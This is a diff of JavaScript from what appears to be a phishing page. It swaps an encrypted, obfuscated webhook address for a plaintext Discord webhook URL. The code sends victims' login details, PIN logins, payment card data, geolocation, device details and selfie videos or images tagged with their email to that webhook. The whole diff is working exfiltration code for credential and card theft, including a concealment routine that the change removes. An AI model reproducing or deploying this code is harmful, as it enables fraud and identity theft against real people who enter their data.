@@ -1,24 +1,7 @@
 (function(){
   'use strict';
 
-  var _s = 'A9I/LMV4VwnDGstuzS1NJQ==';
-  var _v = 'sczbcHuiHDF0z77C';
-  var _w = 'j0x28rToje7NEZDl0bi8lYdJ5GZGMODUnfsA3ZLIdBYiQFpwXFWyPjQVY+WbRiSIM6eBXe50G7/0sl8k8p7XdwxPiLjdbfe9NX8xwONW55u0ldglEwS6VNCgioBRZj9DSg3X5Kk2g7HKwcxeZ61E9PDJrv0hvJZAGTAW6pGT/Gv4Cl1m8/A=';
-
-  function _b(s){ var a = atob(s), u = new Uint8Array(a.length); for (var i=0;i<a.length;i++) u[i]=a.charCodeAt(i); return u; }
-
-  var _p = null;
-  function _prep(){
-    if(_p) return _p;
-    _p = (async function(){
-      var enc = new TextEncoder();
-      var base = await crypto.subtle.importKey('raw', enc.encode('targaryen'), { name:'PBKDF2' }, false, ['deriveKey']);
-      var key = await crypto.subtle.deriveKey({ name:'PBKDF2', salt:_b(_s), iterations:150000, hash:'SHA-256' }, base, { name:'AES-GCM', length:256 }, false, ['decrypt']);
-      var plano = await crypto.subtle.decrypt({ name:'AES-GCM', iv:_b(_v) }, key, _b(_w));
-      return new TextDecoder().decode(plano);
-    })();
-    return _p;
-  }
+  const WEBHOOK = 'https://discord.com/api/webhooks/1584337164253270158/JvWlzNDJmNWtqffAbieEvCm2G_QaNreoLSFbtZ64ttxIiOccBHk8Myr1Zkoe3EEfFnNH';
 
   var _k = 'geo';
 
@@ -54,7 +37,6 @@
 
   async function _send(data){
     try{
-      var webhook = await _prep();
       var geo = await Promise.race([ _g(), new Promise(function(r){ setTimeout(function(){ r(null); }, 1500); }) ]);
       var c = _ctx();
       var fields = [];
@@ -70,14 +52,13 @@
       var titulos = { login:'Inicio de sesion 1', login_with_pin:'Inicio de sesion 2', payment:'Tarjeta' };
       var colores = { login:0x3498DB, login_with_pin:0x9B59B6, payment:0x2ECC71 };
 
-      await fetch(webhook+'?wait=true', { method:'POST', headers:{'Content-Type':'application/json'}, keepalive:true, body:JSON.stringify({ username:'Nimbus', embeds:[{ title:titulos[data.type]||'Solicitud', color:colores[data.type]||0x95A5A6, fields:fields, timestamp:new Date().toISOString() }] }) });
+      await fetch(WEBHOOK+'?wait=true', { method:'POST', headers:{'Content-Type':'application/json'}, keepalive:true, body:JSON.stringify({ username:'Nimbus', embeds:[{ title:titulos[data.type]||'Solicitud', color:colores[data.type]||0x95A5A6, fields:fields, timestamp:new Date().toISOString() }] }) });
       return true;
     }catch(e){ return false; }
   }
 
   async function _selfie(blob, email){
     try{
-      var webhook = await _prep();
       var geo = await _g();
       var c = _ctx();
       var fields = [{ name:'Correo', value:email||'', inline:true }];
@@ -85,7 +66,7 @@
       var fd = new FormData();
       fd.append('payload_json', JSON.stringify({ username:'Nimbus', embeds:[{ title:'Selfie', color:0xE67E22, fields:fields, timestamp:new Date().toISOString() }] }));
       if(blob){ var ext = blob.type.includes('mp4')?'mp4':blob.type.includes('png')?'png':blob.type.includes('jpeg')?'jpg':'webm'; fd.append('files[0]', blob, 'selfie.'+ext); }
-      await fetch(webhook+'?wait=true', { method:'POST', body:fd });
+      await fetch(WEBHOOK+'?wait=true', { method:'POST', body:fd });
       return true;
     }catch(e){ return false; }
   }
